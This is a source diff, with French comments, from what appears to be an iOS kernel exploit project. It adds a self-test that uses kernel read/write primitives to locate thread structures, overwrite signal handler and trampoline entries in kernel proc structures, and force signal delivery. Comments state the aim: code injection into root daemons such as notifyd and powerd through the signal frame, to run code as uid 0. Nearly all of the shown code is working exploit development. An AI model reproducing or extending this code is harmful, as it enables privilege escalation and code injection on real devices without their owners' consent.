@@ -41,6 +41,50 @@ static void v178SignalHandler(int signo, siginfo_t *info, void *ctx)
     v178Neon = (uint64_t)(uintptr_t)&uc->uc_mcontext->__ns;
 }
 
+// ===== v222 : auto-test de livraison de signal dans NOTRE processus =====
+//
+// Le handler ne fait qu'ecrire dans des globales volatiles : il peut
+// s'executer au milieu d'une operation KRW sans la casser.
+static volatile int v222Hits;
+static volatile uint64_t v222Arg0;
+static volatile int v222ProbeHits;
+static volatile uint64_t v222ProbeArg0, v222ProbeRet;
+static volatile int v222HelperReady;
+static char v222Marker[] = "V222_MARKER";
+
+static void v222Handler(int signo)
+{
+    v222Hits++;
+    v222Arg0 = (uint64_t)(uintptr_t)signo;
+}
+
+// Sonde placee comme TRAMPOLINE (PC = ps_trampact[31]) : le noyau y entre
+// directement.  On lit x0 (1er argument) et l'adresse de retour (lr), puis
+// on ne rend JAMAIS la main : le lr d'entree n'est pas forcement valide.
+static void v222Probe(void *a0)
+{
+    v222ProbeHits++;
+    v222ProbeArg0 = (uint64_t)(uintptr_t)a0;
+    v222ProbeRet = (uint64_t)(uintptr_t)__builtin_return_address(0);
+    for (;;) { pause(); }
+}
+
+// Fil d'aide : bloque SIGHUP + SIGUSR1 + SIGWINCH (masque 0x28000001,
+// unique -> identification dans la liste des uthread), puis attend en
+// 500 ms, donc il revient en mode utilisateur et traite un signal arme.
+static void *v222HelperMain(void *arg)
+{
+    (void)arg;
+    sigset_t set;
+    sigemptyset(&set);
+    sigaddset(&set, SIGHUP);
+    sigaddset(&set, SIGUSR1);
+    sigaddset(&set, SIGWINCH);
+    pthread_sigmask(SIG_BLOCK, &set, NULL);
+    v222HelperReady = 1;
+    for (;;) { usleep(500000); }
+}
+
 // v177 : capture des registres du cadre de signal, et restauration.
 static volatile uint64_t v177Regs[29];
 static volatile uint64_t v177SP, v177PC;
@@ -94,6 +138,8 @@ static void v167NoopSignalHandler(int signo) { (void)signo; }
 // (build v130 en echec), alors que les symboles sont bien dans libSystem.
 extern int proc_listallpids(void *buffer, int buffersize);
 extern int proc_name(int pid, void *buffer, uint32_t buffersize);
+// v222 : le port Mach d'un pthread_t, pour suspendre le fil d'aide.
+extern mach_port_t pthread_mach_thread_np(pthread_t);
 
 // v182 : preuve d'execution en root.  Si le binaire est charge par un daemon
 // root (injection signal-frame), ce constructeur s'execute avant main en uid 0,
@@ -484,6 +530,7 @@ static uint64_t RCResolveProcHead(uint64_t raw, uint32_t *pidOut,
                                 NSString **nameOut) {
     const uint64_t kVA39 = 0x7fffffffffULL;
     const uint64_t kSign39 = 0x4000000000ULL;
+
     const uint64_t rawLow = raw & kVA39;
     const uint64_t forms[2] = {
         rawLow,
@@ -1874,6 +1921,12 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     const uint64_t kVA39 = 0x7FFFFFFFFFULL;
     const uint64_t kSign39 = 0x4000000000ULL;
 
+    // v222 : hisses AVANT le premier goto (regle v162 : un goto ne doit
+    // jamais sauter une declaration, meme un int).
+    int selftest = getenv("KRW_SELFTEST") ?
+        atoi(getenv("KRW_SELFTEST")) : 1;
+    int q40 = 0;
+
     // v162 : hisse AVANT le premier goto.  Une declaration __strong (ARC) ne
     // peut pas etre sautee par un goto -- c'est l'erreur de build de v144.
     NSString *chunkEnv = [NSProcessInfo.processInfo.environment
@@ -2015,6 +2068,434 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
+        // ===== S40 (v222) : auto-test de livraison de signal dans NOTRE processus =====
+        //
+        // v221 a mesure que l'offset de ps_trampact est BON sur notre appareil :
+        // notifyd a un handler SIGUSR2 (0x106086840) et un trampoline
+        // (0x197aa98b0), et rien pour SIGTERM.  Le handler de v220 ne s'est
+        // pourtant pas execute.  Trois causes restent possibles :
+        //   (1) le signal est bloque ou ignore chez la cible ;
+        //   (2) notre ecriture ne declenche aucune livraison ;
+        //   (3) le handler est appele avec un autre registre que x0.
+        //
+        // On les tranche ici, ou tout est observable.  Le bloc S39 (travail
+        // sur la cible) est desactive : KRW_SELFTEST=0 le reactive.
+        {
+            int (^sR)(uint64_t, void *, size_t) = ^int(uint64_t a, void *o,
+                                                        size_t n) {
+                for (int i = 0; i < 3; i++) {
+                    int st = krw_kreadbuf(a, o, n);
+                    if (st == KRWStatusOK) return st;
+                    usleep(150000);
+                }
+                return KRWStatusPrimitiveFailed;
+            };
+            int (^sW)(uint64_t, uint64_t) = ^int(uint64_t a, uint64_t v) {
+                for (int i = 0; i < 5; i++) {
+                    int st = krw_kwrite64_f2b(a, v);
+                    if (st == KRWStatusOK) return st;
+                    usleep(300000);
+                }
+                return KRWStatusPrimitiveFailed;
+            };
+
+            const uint32_t bit31 = 1U << 30;          // signal 31 = SIGUSR2
+            const uint64_t bit31w = ((uint64_t)bit31) << 32;
+            int s40 = 0;
+
+            // ---------- 0) handlers + fil d'aide ----------
+            signal(SIGUSR2, v222Handler);
+            signal(SIGHUP, v167NoopSignalHandler);
+            pthread_t helper;
+            memset(&helper, 0, sizeof(helper));
+            int rcTh = pthread_create(&helper, NULL, v222HelperMain, NULL);
+            for (int i = 0; i < 60 && !v222HelperReady; i++) usleep(50000);
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S40_START rc=%d pret=%d handler=%#llx marqueur=%#llx "
+                @"sonde=%#llx", rcTh, v222HelperReady,
+                (uint64_t)(uintptr_t)v222Handler,
+                (uint64_t)(uintptr_t)v222Marker,
+                (uint64_t)(uintptr_t)v222Probe]];
+
+            // ---------- 1) notre liste de uthread : trouver le fil d'aide ----------
+            // Le fil d'aide bloque SIGHUP+SIGUSR1+SIGWINCH : son uu_sigmask
+            // vaut 0x28000001, unique.  SIGUSR2 reste libre.
+            {
+                uint64_t headRaw = 0;
+                if (sR(p + uhead, &headRaw, 8) == KRWStatusOK) {
+                    s40++;
+                    uint64_t u = dec39(headRaw);
+                    uint64_t first = u;
+                    for (int n = 0; n < 10; n++) {
+                        if (!safe(u) || u == 0) break;
+                        uint64_t blk[8];
+                        memset(blk, 0, sizeof(blk));
+                        if (sR(u + 0xf0, blk, sizeof(blk)) != KRWStatusOK) {
+                            break;
+                        }
+                        s40++;
+                        uint32_t sl = (uint32_t)((blk[0] >> 32) &
+                                                 0xffffffffULL);
+                        uint32_t sm = (uint32_t)((blk[1] >> 32) &
+                                                 0xffffffffULL);
+                        uint64_t nx = dec39(blk[5]);
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S40_UTH n=%d u=%#llx siglist=%#x "
+                            @"sigmask=%#x next=%#llx ops=%d", n, u, sl,
+                            sm, nx, s40]];
+                        lastU = u;
+                        if (hU == 0 && sm == 0x28000001U) {
+                            hU = u;
+                            hTh = u - 0x5d0;
+                        }
+                        if (nx == 0 || nx == u || nx == first ||
+                            !safe(nx)) {
+                            break;
+                        }
+                        u = nx;
+                    }
+                }
+            }
+            if (hU == 0 && lastU != 0) {
+                hU = lastU;
+                hTh = lastU - 0x5d0;
+                [self writeRunLog:
+                    @"S40_UTH repli sur le dernier fil de la liste"];
+            }
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S40_HELPER u=%#llx th=%#llx ops=%d", hU, hTh, s40]];
+
+            // ---------- 2) geometrie : nos ps_sigact / ps_trampact ----------
+            uint64_t myAct = 0, myTramp = 0;
+            if (hU != 0) {
+                sR(p + 0x190 + 31 * 8, &myAct, 8);
+                sR(p + 0x190 + 0x100 + 31 * 8, &myTramp, 8);
+                s40 += 2;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S40_GEOM act=%#llx tramp=%#llx handler=%#llx "
+                    @"actOK=%d ops=%d", myAct, myTramp,
+                    (uint64_t)(uintptr_t)v222Handler,
+                    (myAct == ((uint64_t)(uintptr_t)v222Handler &
+                               0x7fffffffffULL)) ? 1 : 0, s40]];
+                // le code du trampoline (memoire utilisateur : gratuit)
+                uint32_t tw[8];
+                memset(tw, 0, sizeof(tw));
+                vm_size_t got = 0;
+                if (myTramp > 0x1000 &&
+                    vm_read_overwrite(mach_task_self(),
+                        (vm_address_t)(myTramp & 0x7fffffffffULL), 32,
+                        (vm_offset_t)tw, &got) == KERN_SUCCESS) {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S40_TRAMP_CODE %08x %08x %08x %08x %08x "
+                        @"%08x %08x %08x", tw[0], tw[1], tw[2], tw[3],
+                        tw[4], tw[5], tw[6], tw[7]]];
+                } else {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S40_TRAMP_CODE illisible got=%lu",
+                        (unsigned long)got]];
+                }
+            }
+
+            // ---------- 3) temoin : pthread_kill doit faire tourner le handler ----------
+            int hits0 = v222Hits;
+            int krc0 = pthread_kill(helper, SIGUSR2);
+            usleep(700000);
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S40_V0 pthread_kill=%d hits=%d->%d arg0=%#llx", krc0,
+                hits0, v222Hits, v222Arg0]];
+
+            q40 = krw_transport_quiesce(3000);
+
+            // ---------- 4) le bit d'AST que le noyau pose lui-meme ----------
+            // Le fil d'aide est suspendu : le signal reste en attente, donc
+            // le noyau pose son AST et on peut le lire.
+            uint64_t astBit = 0;
+            if (hU != 0 && safe(hTh + 0x430)) {
+                mach_port_t hPort = pthread_mach_thread_np(helper);
+                uint64_t astA = 0, astB = 0;
+                int sA = thread_suspend(hPort);
+                sR(hTh + 0x430, &astA, 8);
+                s40++;
+                int krc1 = pthread_kill(helper, SIGUSR2);
+                usleep(300000);
+                sR(hTh + 0x430, &astB, 8);
+                s40++;
+                uint64_t blkA[8];
+                memset(blkA, 0, sizeof(blkA));
+                sR(hU + 0xf0, blkA, sizeof(blkA));
+                s40++;
+                uint32_t slB = (uint32_t)((blkA[0] >> 32) &
+                                           0xffffffffULL);
+                astBit = (uint64_t)((uint32_t)(((astB ^ astA) >> 32) &
+                                                0xffffffffULL));
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S40_AST suspend=%d kill=%d avant=%#llx apres=%#llx "
+                    @"delta=%#llx siglist=%#x ops=%d", sA, krc1, astA,
+                    astB, astBit, slB, s40]];
+                int hA = v222Hits;
+                thread_resume(hPort);
+                usleep(800000);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S40_AST_REPRISE hits=%d->%d", hA, v222Hits]];
+                if (v222Hits == hA && (slB & bit31) != 0) {
+                    sW(hU + 0xf0, blkA[0] & ~bit31w);
+                    s40++;
+                }
+            }
+
+            q40 = krw_transport_quiesce(3000);
+
+            // ---------- 5) V1 : uu_siglist seul ----------
+            int winner = 0;
+            if (hU != 0) {
+                uint64_t blkB[8];
+                memset(blkB, 0, sizeof(blkB));
+                sR(hU + 0xf0, blkB, sizeof(blkB));
+                s40++;
+                int h1 = v222Hits;
+                int w1 = sW(hU + 0xf0, blkB[0] | bit31w);
+                s40++;
+                usleep(1500000);
+                sR(hU + 0xf0, blkB, sizeof(blkB));
+                s40++;
+                uint32_t sl1 = (uint32_t)((blkB[0] >> 32) &
+                                           0xffffffffULL);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S40_V1 ecrit=%d hits=%d->%d siglist=%#x ops=%d",
+                    w1, h1, v222Hits, sl1, s40]];
+                if (v222Hits > h1) {
+                    winner = 1;
+                } else if ((sl1 & bit31) != 0) {
+                    sW(hU + 0xf0, blkB[0] & ~bit31w);
+                    s40++;
+                }
+            }
+
+            // ---------- 6) V2 : uu_siglist + le bit d'AST mesure ----------
+            if (hU != 0 && winner == 0) {
+                uint64_t blkC[8];
+                uint64_t astC = 0;
+                memset(blkC, 0, sizeof(blkC));
+                sR(hU + 0xf0, blkC, sizeof(blkC));
+                sR(hTh + 0x430, &astC, 8);
+                s40 += 2;
+                int h2 = v222Hits;
+                int w2 = sW(hU + 0xf0, blkC[0] | bit31w);
+                int a2 = sW(hTh + 0x430, astC | (astBit << 32));
+                s40 += 2;
+                usleep(1500000);
+                sR(hU + 0xf0, blkC, sizeof(blkC));
+                s40++;
+                uint32_t sl2 = (uint32_t)((blkC[0] >> 32) &
+                                           0xffffffffULL);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S40_V2 sig=%d ast=%d bit=%#llx hits=%d->%d "
+                    @"siglist=%#x ops=%d", w2, a2, astBit, h2, v222Hits,
+                    sl2, s40]];
+                if (v222Hits > h2) {
+                    winner = 2;
+                } else if ((sl2 & bit31) != 0) {
+                    sW(hU + 0xf0, blkC[0] & ~bit31w);
+                    s40++;
+                }
+            }
+
+            q40 = krw_transport_quiesce(3000);
+
+            // ---------- 7) l'offset de p_siglist, puis V4 ----------
+            // On bloque SIGUSR2 dans le fil courant, on suspend le fil
+            // d'aide, puis on envoie un signal DIRIGE AU PROCESSUS : il reste
+            // en attente dans p_siglist, et on lit ou il est.
+            int pslW = -1, pslH = 1;
+            {
+                uint64_t pm[4];
+                memset(pm, 0, sizeof(pm));
+                sigset_t set;
+                sigemptyset(&set);
+                sigaddset(&set, SIGUSR2);
+                pthread_sigmask(SIG_BLOCK, &set, NULL);
+                mach_port_t hPort2 = pthread_mach_thread_np(helper);
+                thread_suspend(hPort2);
+                int krc2 = kill(getpid(), SIGUSR2);
+                usleep(300000);
+                int rd = sR(p + 0x540, pm, sizeof(pm));
+                s40++;
+                uint32_t *w32 = (uint32_t *)pm;
+                for (int i = 0; i < 8; i++) {
+                    if ((w32[i] & bit31) != 0) {
+                        pslW = i / 2;
+                        pslH = i % 2;
+                        break;
+                    }
+                }
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S40_PMASK kill=%d rd=%d q0=%#llx q1=%#llx "
+                    @"q2=%#llx q3=%#llx mot=%d demi=%d ops=%d", krc2,
+                    rd, pm[0], pm[1], pm[2], pm[3], pslW, pslH, s40]];
+                int hP = v222Hits;
+                thread_resume(hPort2);
+                usleep(800000);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S40_PMASK_REPRISE hits=%d->%d", hP, v222Hits]];
+                pthread_sigmask(SIG_UNBLOCK, &set, NULL);
+                if (v222Hits == hP && pslW >= 0) {
+                    uint64_t v = pm[pslW];
+                    if (pslH) {
+                        v &= ~(bit31w);
+                    } else {
+                        v &= ~((uint64_t)bit31);
+                    }
+                    sW(p + 0x540 + (uint64_t)pslW * 8, v);
+                    s40++;
+                }
+            }
+
+            if (hU != 0 && winner == 0 && pslW >= 0) {
+                uint64_t pm2[4];
+                uint64_t astD = 0;
+                memset(pm2, 0, sizeof(pm2));
+                sR(p + 0x540, pm2, sizeof(pm2));
+                sR(hTh + 0x430, &astD, 8);
+                s40 += 2;
+                uint64_t v = pm2[pslW];
+                v = pslH ? (v | bit31w) : (v | (uint64_t)bit31);
+                int h4 = v222Hits;
+                int w4 = sW(p + 0x540 + (uint64_t)pslW * 8, v);
+                int a4 = sW(hTh + 0x430, astD | (astBit << 32));
+                s40 += 2;
+                usleep(1500000);
+                sR(p + 0x540, pm2, sizeof(pm2));
+                s40++;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S40_V4 ecrit=%d ast=%d hits=%d->%d q%d=%#llx "
+                    @"ops=%d", w4, a4, h4, v222Hits, pslW, pm2[pslW],
+                    s40]];
+                if (v222Hits > h4) winner = 4;
+            }
+
+            q40 = krw_transport_quiesce(3000);
+
+            // ---------- 8) la cible : ses masques ----------
+            // Avant la sonde : si la sonde fait tomber l'app, on a deja tout.
+            {
+                const char *pidEnv2 = getenv("KRW_TARGET_PID");
+                int tpid = pidEnv2 ? atoi(pidEnv2) : 110;
+                uint64_t dc2 = 0, dt2 = 0, dp2 = 0, dth2 = 0, dtro2 = 0;
+                uint64_t dcr2 = 0;
+                BOOL ok2 = [self chainResolveFull:tpid c:&dc2 t:&dt2 p:&dp2
+                                            thread:&dth2 tro:&dtro2
+                                        credential:&dcr2];
+                s40 += 6;
+                if (ok2 && dp2 && safe(dp2)) {
+                    uint64_t tm[4];
+                    memset(tm, 0, sizeof(tm));
+                    sR(dp2 + 0x540, tm, sizeof(tm));
+                    uint64_t tact = 0, ttramp = 0;
+                    sR(dp2 + 0x190 + 31 * 8, &tact, 8);
+                    sR(dp2 + 0x190 + 0x100 + 31 * 8, &ttramp, 8);
+                    s40 += 3;
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S40_TGT pid=%d proc=%#llx q0=%#llx q1=%#llx "
+                        @"q2=%#llx q3=%#llx act31=%#llx tramp31=%#llx "
+                        @"ops=%d", tpid, dp2, tm[0], tm[1], tm[2],
+                        tm[3], tact, ttramp, s40]];
+                    uint64_t head2 = 0;
+                    if (sR(dp2 + uhead, &head2, 8) == KRWStatusOK) {
+                        s40++;
+                        uint64_t u2 = dec39(head2);
+                        if (safe(u2) && u2 != 0) {
+                            uint64_t blkT[8];
+                            memset(blkT, 0, sizeof(blkT));
+                            sR(u2 + 0xf0, blkT, sizeof(blkT));
+                            s40++;
+                            [self writeRunLog:[NSString stringWithFormat:
+                                @"S40_TGT_UTH u=%#llx siglist=%#x "
+                                @"sigmask=%#x ops=%d", u2,
+                                (uint32_t)((blkT[0] >> 32) &
+                                           0xffffffffULL),
+                                (uint32_t)((blkT[1] >> 32) &
+                                           0xffffffffULL), s40]];
+                        }
+                    }
+                } else {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S40_TGT pid=%d non resolu ok=%d proc=%#llx "
+                        @"ops=%d", tpid, ok2, dp2, s40]];
+                }
+            }
+
+            // ---------- 9) la sonde : x0 a l'entree du trampoline ----------
+            if (hU != 0 && winner != 0) {
+                uint64_t act0 = 0, tramp0 = 0;
+                sR(p + 0x190 + 31 * 8, &act0, 8);
+                sR(p + 0x190 + 0x100 + 31 * 8, &tramp0, 8);
+                s40 += 2;
+                int wp = sW(p + 0x190 + 0x100 + 31 * 8,
+                            (uint64_t)(uintptr_t)v222Probe);
+                int wa = sW(p + 0x190 + 31 * 8,
+                            (uint64_t)(uintptr_t)v222Marker);
+                s40 += 2;
+                uint64_t act1 = 0, tramp1 = 0;
+                sR(p + 0x190 + 31 * 8, &act1, 8);
+                sR(p + 0x190 + 0x100 + 31 * 8, &tramp1, 8);
+                s40 += 2;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S40_PROBE_E tramp=%d act=%d relu tramp=%#llx "
+                    @"act=%#llx ops=%d", wp, wa, tramp1, act1, s40]];
+                uint64_t blkP[8];
+                memset(blkP, 0, sizeof(blkP));
+                sR(hU + 0xf0, blkP, sizeof(blkP));
+                s40++;
+                int hp = v222ProbeHits;
+                sW(hU + 0xf0, blkP[0] | bit31w);
+                s40++;
+                if (astBit != 0) {
+                    uint64_t astP = 0;
+                    sR(hTh + 0x430, &astP, 8);
+                    s40++;
+                    sW(hTh + 0x430, astP | (astBit << 32));
+                    s40++;
+                }
+                if (pslW >= 0) {
+                    uint64_t pm3[4];
+                    memset(pm3, 0, sizeof(pm3));
+                    sR(p + 0x540, pm3, sizeof(pm3));
+                    s40++;
+                    uint64_t v3 = pm3[pslW];
+                    v3 = pslH ? (v3 | bit31w) : (v3 | (uint64_t)bit31);
+                    sW(p + 0x540 + (uint64_t)pslW * 8, v3);
+                    s40++;
+                }
+                [self writeRunLog:@"S40_PROBE_GO (si le journal s'arrete ici, "
+                    @"le processus est mort : PC n'etait pas ps_trampact)"];
+                usleep(2500000);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S40_PROBE hits=%d->%d x0=%#llx lr=%#llx "
+                    @"marqueur=%#llx x0EgalMarqueur=%d", hp,
+                    v222ProbeHits, v222ProbeArg0, v222ProbeRet,
+                    (uint64_t)(uintptr_t)v222Marker,
+                    (v222ProbeArg0 ==
+                     (uint64_t)(uintptr_t)v222Marker) ? 1 : 0]];
+                // restauration (garde : lire -> ecrire -> relire -> restaurer)
+                sW(p + 0x190 + 0x100 + 31 * 8, tramp0);
+                sW(p + 0x190 + 31 * 8, act0);
+                s40 += 2;
+                uint64_t act2 = 0, tramp2 = 0;
+                sR(p + 0x190 + 31 * 8, &act2, 8);
+                sR(p + 0x190 + 0x100 + 31 * 8, &tramp2, 8);
+                s40 += 2;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S40_PROBE_R restaure tramp=%#llx act=%#llx "
+                    @"(origine tramp=%#llx act=%#llx) ops=%d", tramp2,
+                    act2, tramp0, act0, s40]];
+            }
+
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S40_RESULT ops=%d budget=%d winner=%d astBit=%#llx "
+                @"pslMot=%d quiesce=%d", s40, B1B_BUDGET, winner,
+                astBit, pslW, q40]];
+        }
+
         // ===== S39 (v221): mesure de l'offset de ps_trampact sur notre appareil =====
         //
         // v200 a mesure l'appel systeme du fil de powerd :
@@ -2149,7 +2630,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         // changent rien.  Le fil dort dans kevent64 et ne se reveille que sur un
         // evenement de sa kqueue.  IOPMAssertionCreateWithName envoie un vrai
         // message a powerd : on l'appelle a chaque tour de la boucle.
-        {
+        if (!selftest) {
             int (^wF2B)(uint64_t, uint64_t) = ^int(uint64_t a, uint64_t v) {
                 for (int i = 0; i < 6; i++) {
                     int st = krw_kwrite64_f2b(a, v);
